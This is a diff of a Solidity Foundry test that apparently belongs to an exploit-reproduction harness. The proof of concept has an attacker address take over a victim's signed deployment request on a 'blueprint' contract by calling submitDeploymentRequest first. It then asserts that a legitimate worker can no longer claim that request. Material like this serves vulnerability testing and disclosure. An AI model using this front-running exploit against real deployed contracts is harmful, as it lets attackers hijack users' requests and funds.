@@ -4,66 +4,51 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L04_r1 is ExhibitHarness {
-    uint256 private constant VICTIM_PK = 0xB0B;
-    address private victim;
-    address private attacker;
-    address private worker;
-    string private constant BASE64 = "base64Proposal";
-    string private constant SERVER = "app.crestal.network";
-
     function exploit() internal override {
-        victim = vm.addr(VICTIM_PK);
-        attacker = address(0xBAD);
-        worker = address(0x1234);
-
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_admin_action", 1);
 
-        _setupPayment();
+        address attacker = address(0xBEEF);
+        address legitWorker = address(0xCAFE);
+        uint256 victimPk = 0xA11CE;
 
-        bytes32 projA = keccak256("projA");
-        bytes32 reqA = _createSignedRequest(projA);
-        vm.prank(worker);
+        _attacker(attacker);
+
+        // Baseline: a legitimate worker can claim a fresh signed deployment request.
+        bytes32 pidA = keccak256("project-A");
+        bytes32 reqA = _submitSignedRequest(pidA, victimPk, "proposal-A", "https://a.example");
+
+        vm.prank(legitWorker);
         bool okBefore = _probe(
-            "submitDeploymentRequest",
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, reqA)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA)
         );
-        assertTrue(okBefore, "before probe failed");
+        assertTrue(okBefore, "baseline legitimate claim failed");
 
-        bytes32 projB = keccak256("projB");
-        bytes32 reqB = _createSignedRequest(projB);
+        // Attack: relayer submits victim's signed request, attacker worker immediately claims it.
+        bytes32 pidB = keccak256("project-B");
+        bytes32 reqB = _submitSignedRequest(pidB, victimPk, "proposal-B", "https://b.example");
+
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projB, reqB);
+        blueprint.submitDeploymentRequest(pidB, reqB);
 
-        vm.prank(worker);
+        // A fresh legitimate claim on the attacked request must now fail.
+        vm.prank(legitWorker);
         bool okAfter = _probe(
-            "submitDeploymentRequest",
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, reqB)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB)
         );
-        assertFalse(okAfter, "after probe succeeded");
+        assertFalse(okAfter, "legitimate worker could still claim after attacker pickup");
     }
 
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createSignedRequest(bytes32 projectId) private returns (bytes32 requestID) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, BASE64, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
+    function _submitSignedRequest(bytes32 pid, uint256 pk, string memory proposal, string memory url)
+        private
+        returns (bytes32)
+    {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
         bytes memory sig = abi.encodePacked(r, s, v);
-        requestID = blueprint.createAgentWithTokenWithSig(
-            projectId, BASE64, address(0), SERVER, address(mockToken), sig
-        );
+        return blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url, sig);
     }
 }
